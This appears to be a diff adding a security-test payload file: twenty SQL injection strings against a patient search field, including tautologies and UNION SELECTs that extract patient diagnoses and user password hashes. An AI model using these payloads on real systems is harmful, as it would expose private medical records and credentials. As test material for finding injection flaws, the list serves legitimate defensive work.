@@ -1,0 +1,22 @@
+# Attack 1: SQL injection payloads for the patient search field (20).
+# The vulnerable query is: ... full_name LIKE '%<payload>%'
+' OR '1'='1' OR '
+' OR 1=1 --
+%' OR 1=1 --
+' OR 'a'='a' --
+x' OR full_name LIKE '%
+' OR owner_user_id IS NULL --
+' OR owner_user_id <> 1 --
+' OR id > 1 --
+' OR diagnosis LIKE '%CANARY%' --
+' OR (1=1) --
+' UNION SELECT id, full_name, date_of_birth, diagnosis FROM patients --
+' UNION SELECT id, username, role, password_hash FROM users --
+' UNION SELECT 1, group_concat(diagnosis), 2, 3 FROM patients --
+' UNION SELECT 1, sqlite_version(), 2, group_concat(full_name || ':' || diagnosis) FROM patients --
+' UNION ALL SELECT id, full_name, date_of_birth, diagnosis FROM patients WHERE '1'='1' --
+' OR 1=1 LIMIT 5 --
+' OR length(diagnosis) > 0 --
+'/**/OR/**/1=1/**/--
+' Or 1 = 1 --
+' OR '1'='1' /*
